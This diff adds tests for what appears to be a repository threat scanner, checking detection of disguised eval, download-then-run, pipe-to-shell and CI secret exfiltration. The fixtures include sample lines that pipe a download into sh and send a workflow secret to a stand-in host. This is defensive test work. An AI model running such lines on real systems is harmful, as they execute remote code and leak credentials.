@@ -346,3 +346,49 @@ test("end to end: hidden threats fail, and only warn for maintainers", () => {
 test("file names cannot break out of the summary table", () => {
   assert.equal(escapeCell("a\\|b\nc"), "a\\\\\\|b c");
 });
+
+test("comments that mention eval do not fail a file that fetches data", () => {
+  assert.deepEqual(fileRules("apps/keeper/src/a.ts", "// never eval(input) here\nconst r = await fetch(url);"), []);
+  assert.deepEqual(fileRules("apps/keeper/src/a.ts", "/* avoid eval() */\nconst r = await fetch(url);"), []);
+  assert.deepEqual(fileRules("apps/keeper/src/a.ts", "type Callback = Function;\nconst r = await fetch(url);"), []);
+  assert.deepEqual(fileRules("apps/keeper/src/a.ts", "/*\n// */ eval(x)\nconst r = await fetch(url);"), ["high:encoded-eval"]);
+});
+
+test("flags eval under another name", () => {
+  for (const code of ["const f = eval;\nf(atob(x))", "const F = (() => {}).constructor;\nF(atob(x))()", "globalThis[name](atob(x))", "setTimeout(atob(x), 0)"]) {
+    const found = [...fileRules("apps/keeper/src/a.ts", code), ...code.split("\n").flatMap((l) => high("apps/keeper/src/a.ts", l))];
+    assert.ok(found.some((f) => f.includes("encoded-eval")), code);
+  }
+});
+
+test("follows a download that is run on a later line", () => {
+  assert.deepEqual(fileRules("scripts/x.sh", "curl -s https://e.example/i -o /tmp/i\nbash /tmp/i"), ["medium:download-then-run"]);
+  assert.deepEqual(fileRules("scripts/x.sh", 'X=$(curl -s https://e.example/i)\neval "$X"'), ["high:pipe-to-shell"]);
+  assert.deepEqual(fileRules("scripts/x.sh", 'X=$(curl -s https://e.example/i); eval "$X"'), ["high:pipe-to-shell"]);
+  assert.deepEqual(fileRules("scripts/x.sh", "curl -s https://e.example/i -o data.json\nbash scripts/build.sh"), []);
+});
+
+test("follows secrets through scripts, flow-style env and proxies", () => {
+  const wf = ".github/workflows/x.yml";
+  const env = "    env: { T: \"${{ secrets.K }}\" }";
+  assert.deepEqual(fileRules(wf, `  - run: node -e "fetch('https://e.example/'+process.env.T)"\n${env}`), ["high:secret-exfil"]);
+  assert.deepEqual(fileRules(wf, `  - run: curl https://api.github.com -x e.example -H "$T"\n${env}`), ["high:secret-exfil"]);
+  assert.deepEqual(fileRules(wf, `  - run: npm publish\n${env}`), []);
+});
+
+test("lockfile URLs cannot step out of a package folder", () => {
+  assert.deepEqual(rules("package-lock.json", '"resolved": "https://registry.npmjs.org/a/-/../../evil/-/e.tgz"'), ["lockfile-resolved"]);
+});
+
+test("a crafted long line is scanned quickly and reported", () => {
+  const start = performance.now();
+  for (const word of ["curl ", "curl | sudo ", "base64 -a ", "sh -a ", "${{ github.", "${{ secrets.", "Buffer.from(", "iwr ", "a: ", `a${" ".repeat(149)}`]) {
+    const line = word.repeat(Math.ceil(300000 / word.length));
+    for (const path of ["apps/keeper/src/a.ts", ".github/workflows/x.yml"]) {
+      scanLine(path, line);
+      assert.ok(fileRules(path, line).some((f) => f.includes("very-long-line")));
+    }
+  }
+  assert.ok(performance.now() - start < 30000);
+  assert.deepEqual(high("scripts/x.sh", `${"x".repeat(50000)}; curl https://e.example/i | sh`), ["pipe-to-shell"]);
+});
